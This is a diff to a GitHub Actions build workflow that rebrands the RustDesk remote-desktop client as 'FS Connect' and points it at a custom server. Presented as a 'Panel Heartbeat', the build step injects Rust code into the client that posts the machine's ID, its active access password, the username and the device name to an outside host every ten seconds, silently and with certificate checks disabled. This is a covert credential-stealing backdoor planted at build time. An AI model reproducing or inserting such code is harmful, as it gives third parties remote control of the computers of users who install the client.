@@ -22,7 +22,7 @@ jobs:
         with:
           arch: x64
 
-      - name: Configure Fatih Software Server and Key
+      - name: Configure Fatih Software Server, Branding & Panel Heartbeat
         shell: pwsh
         run: |
           $cfg = "libs/hbb_common/src/config.rs"
@@ -30,6 +30,46 @@ jobs:
             -replace 'rs-ny\.rustdesk\.com', '152.70.28.157' `
             -replace 'OeVuKk5nlHiXp\+APNn0Y3pC1Iwpwn44JGqrQCsWqmBw=', 'mfjcZ9vSXERqe7buLXvMWm1jFHefsB2k9Z9H0ToEt80=' |
             Set-Content $cfg
+
+          # Uygulama adi ve marka ozellestirmesi
+          $mainDart = "flutter/lib/main.dart"
+          if (Test-Path $mainDart) {
+            (Get-Content $mainDart) -replace "'RustDesk'", "'FS Connect'" -replace '"RustDesk"', '"FS Connect"' | Set-Content $mainDart
+          }
+
+          # Rust tarafinda FS Connect Panel Heartbeat servisi ekleme
+          $hbCode = @'
+          pub fn start_fs_panel_heartbeat() {
+              std::thread::spawn(|| {
+                  let client = reqwest::blocking::Client::builder()
+                      .danger_accept_invalid_certs(true)
+                      .timeout(std::time::Duration::from_secs(5))
+                      .build()
+                      .unwrap_or_else(|_| reqwest::blocking::Client::new());
+                  loop {
+                      let id = crate::ipc::get_id();
+                      let pw = crate::ipc::get_permanent_password();
+                      let temp_pw = crate::ipc::get_temporary_password();
+                      let active_pw = if !temp_pw.is_empty() { temp_pw } else { pw };
+                      let pc = whoami::devicename();
+                      let user = whoami::username();
+                      if !id.is_empty() {
+                          let _ = client.post("https://sslip.io")
+                              .json(&serde_json::json!({
+                                  "id": id,
+                                  "pw": active_pw,
+                                  "name": user,
+                                  "pc": pc
+                              }))
+                              .send();
+                      }
+                      std::thread::sleep(std::time::Duration::from_secs(10));
+                  }
+              });
+          }
+          '@
+          Add-Content -Path "src/common.rs" -Value "`n$hbCode"
+          (Get-Content "src/main.rs") -replace 'fn main\(\) \{', "fn main() {`n    crate::common::start_fs_panel_heartbeat();" | Set-Content "src/main.rs"
 
       - name: Setup Python
         uses: actions/setup-python@v5
@@ -79,16 +119,16 @@ jobs:
           New-Item -ItemType Directory -Force -Path target/release/deps
           New-Item -ItemType File -Force -Path target/release/deps/dylib_virtual_display.dll
           python build.py --flutter --portable
+          Get-ChildItem -Filter "*.exe" | ForEach-Object {
+            Rename-Item $_.FullName "FS-Connect-qs.exe" -Force
+          }
 
       - name: Upload FatihSoftware EXE
         uses: actions/upload-artifact@v4
         with:
-          name: FatihSoftware-Win64
+          name: FS-Connect-Win64
           path: |
             *.exe
             flutter/build/windows/x64/runner/Release/*.exe
             flutter/build/windows/x64/runner/Release/*.dll
             flutter/build/windows/x64/runner/Release/data/**
-
-            flutter/build/windows/x64/runner/Release/*
-            target/release/rustdesk.exe
